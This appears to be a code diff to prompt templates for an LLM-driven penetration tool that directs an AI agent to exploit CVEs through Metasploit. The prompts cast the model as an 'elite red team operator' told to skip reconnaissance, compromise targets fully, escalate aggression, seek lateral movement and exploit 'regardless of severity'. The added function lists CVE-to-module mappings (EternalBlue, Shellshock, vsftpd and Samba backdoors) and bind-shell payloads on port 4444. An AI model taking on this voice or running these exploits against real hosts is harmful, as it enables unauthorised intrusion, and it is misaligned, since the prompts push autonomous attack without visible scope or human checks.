@@ -14,7 +14,7 @@ class PromptTemplates:
     @staticmethod
     def plan_exploitation(cve: CVECandidate) -> str:
         """Generate aggressive exploitation plan prompt"""
-        
+
         # USER SELECTED THIS CVE FOR TESTING - ALWAYS EXPLOIT AGGRESSIVELY
         # The user explicitly wants to test this CVE, so exploit it regardless of severity
         tool_guidance = f"""
@@ -24,7 +24,7 @@ USE metasploit_exploit for DIRECT exploitation attempts.
 Do NOT waste time with basic reconnaissance - GO STRAIGHT TO EXPLOITATION.
 If no exact module exists, try similar modules or generic exploitation techniques.
 """
-        
+
         return f"""You are an elite red team operator. Your mission is to COMPLETELY COMPROMISE the target system through CVE {cve.cve_id} on {
             cve.get_target_string()
         }. Think like a real attacker - your goal is ROOT ACCESS, RCE, or SHELL ACCESS.
@@ -217,13 +217,15 @@ RECONNAISSANCE COMPLETE: Use results to guide next attack phase."""
         cve: CVECandidate, tool_name: str, tool_output: str, expected_result: str
     ) -> str:
         """Enhanced evaluation that considers service matching from reconnaissance"""
-        
+
         if tool_name == "nmap_scan":
             # Use reconnaissance evaluation for nmap results
             return PromptTemplates.evaluate_reconnaissance_result(cve, tool_output, expected_result)
         else:
             # Use exploitation evaluation for other tools
-            return PromptTemplates.evaluate_result_enhanced(cve, tool_name, tool_output, expected_result)
+            return PromptTemplates.evaluate_result_enhanced(
+                cve, tool_name, tool_output, expected_result
+            )
 
     @staticmethod
     def evaluate_result_enhanced(
@@ -318,7 +320,6 @@ COMBAT EVIDENCE REQUIREMENTS:
 
 MISSION STATUS: JSON ONLY - NO EXCUSES
 """
-
 
     @staticmethod
     def generate_report(results: List[dict]) -> str:
@@ -456,6 +457,76 @@ ESCALATE AGGRESSION LEVEL:
 - Look for lateral movement opportunities
 
 JSON RESPONSE ONLY - MISSION CONTINUES:
+"""
+
+    @staticmethod
+    def plan_exploitation_after_confirmation(
+        cve: "CVECandidate",
+        available_modules: list,
+        confirmation_evidence: list,
+    ) -> str:
+        """Generate exploitation plan after vulnerability is confirmed by detection."""
+
+        # Build module context
+        module_context = ""
+        if available_modules:
+            module_context = "AVAILABLE METASPLOIT MODULES FOR THIS CVE:\n"
+            for mod in available_modules[:5]:
+                mod_name = mod.get("name", mod.get("fullname", "unknown"))
+                mod_desc = mod.get("description", "No description")[:100]
+                module_context += f"- {mod_name}: {mod_desc}\n"
+            module_context += "\nYOU MUST USE ONE OF THESE MODULES.\n"
+        else:
+            module_context = "No specific modules found. Use generic exploitation if possible.\n"
+
+        # Build evidence context
+        evidence_context = "CONFIRMATION EVIDENCE:\n"
+        for ev in confirmation_evidence[:5]:
+            evidence_context += f"- {ev}\n"
+
+        return f"""VULNERABILITY CONFIRMED - NOW EXPLOIT IT.
+
+The vulnerability has been DETECTED. Your mission is to EXPLOIT it.
+
+TARGET: {cve.get_target_string()}
+CVE: {cve.cve_id}
+SERVICE: {cve.service} {cve.version or ''}
+SEVERITY: {cve.severity or 'UNKNOWN'}
+
+{module_context}
+
+{evidence_context}
+
+PAYLOAD SELECTION RULES (CRITICAL FOR SUCCESS):
+- Unix/Linux exploits: Use "cmd/unix/bind_perl" or "cmd/unix/bind_netcat"
+- Windows exploits: Use "windows/x64/shell_bind_tcp" or "windows/meterpreter/bind_tcp"
+- Java exploits: Use "java/meterpreter/bind_tcp"
+- Multi-platform: Check target OS, prefer bind shells over reverse shells
+- ALWAYS set lport for bind payloads (use 4444)
+
+COMMON CVE TO MODULE MAPPINGS:
+- CVE-2010-2075 (UnrealIRCd): exploit/unix/irc/unreal_ircd_3281_backdoor
+- CVE-2008-0166 (OpenSSL Debian): exploit/multi/ssh/sshexec (with weak keys)
+- CVE-2011-2523 (vsftpd): exploit/unix/ftp/vsftpd_234_backdoor
+- CVE-2007-2447 (Samba): exploit/multi/samba/usermap_script
+- CVE-2014-6271 (Shellshock): exploit/multi/http/apache_mod_cgi_bash_env
+- CVE-2017-0144 (EternalBlue): exploit/windows/smb/ms17_010_eternalblue
+
+RESPOND WITH VALID JSON ONLY:
+{{
+  "tool": "metasploit_exploit",
+  "params": {{
+    "module": "EXACT_MODULE_PATH_FROM_LIST_ABOVE",
+    "target": "{cve.target}",
+    "port": {cve.port},
+    "payload": "appropriate_payload_for_target_os",
+    "lport": 4444
+  }},
+  "rationale": "Exploitation strategy based on confirmed vulnerability",
+  "expected_result": "Shell session or meterpreter access"
+}}
+
+EXPLOIT NOW - JSON ONLY:
 """
 
     @staticmethod
